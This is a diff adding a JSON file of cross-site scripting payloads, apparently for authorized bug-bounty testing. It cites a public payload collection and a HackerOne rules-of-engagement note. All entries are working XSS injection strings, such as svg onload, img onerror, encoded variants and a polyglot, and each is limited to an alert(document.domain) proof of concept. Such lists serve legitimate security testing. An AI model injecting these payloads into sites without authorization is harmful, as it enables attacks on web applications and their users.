@@ -1,0 +1,26 @@
+{
+  "type": "xss",
+  "updated": "2026-11-02T00:57:59.487404",
+  "verified_source": "https://raw.githubusercontent.com/swisskyrepo/PayloadsAllTheThings/master/XSS%20Injection/README.md",
+  "safe_payloads": [
+    "<svg onload=alert(document.domain)>",
+    "<img src=x onerror=alert(document.domain)>",
+    "<details open ontoggle=alert(document.domain)>",
+    "<iframe srcdoc=\"<svg onload=alert(document.domain)>\">",
+    "\"><svg onload=alert(document.domain)>",
+    "'-alert(document.domain)-'",
+    "<ScRiPt>alert(document.domain)</ScRiPt>",
+    "<svg%0aonload%0a=alert(document.domain)>",
+    "%253Csvg%2520onload%253Dalert(document.domain)%253E",
+    "<sVg/onload=alert(document.domain)>",
+    "<marquee loop=1 behavior=slide width=0 onstart=alert(document.domain)>",
+    "<svg onload=alert(String.fromCharCode(88,83,83))>",
+    "jaVasCript:/*--></title></style></textarea></script></xss><svg/onload=alert(document.domain)>",
+    "<img src=1 onerror=alert(document.domain)>",
+    "<svg\fonload=alert(document.domain)>",
+    "<svg onload=alert(document.domain)//\n<svg/onload=alert(String.fromCharCode(88,83,83))>",
+    "<input autofocus onfocus=alert(document.domain)>",
+    "<select autofocus onfocus=alert(document.domain)>"
+  ],
+  "note": "Safe PoC only: alert(document.domain), @@version, hostname, example.com, 2 test accounts, RoE X-HackerOne-Research radicalglitch IP REDACTED rate limit 1 req/sec Reference ID handling"
+}
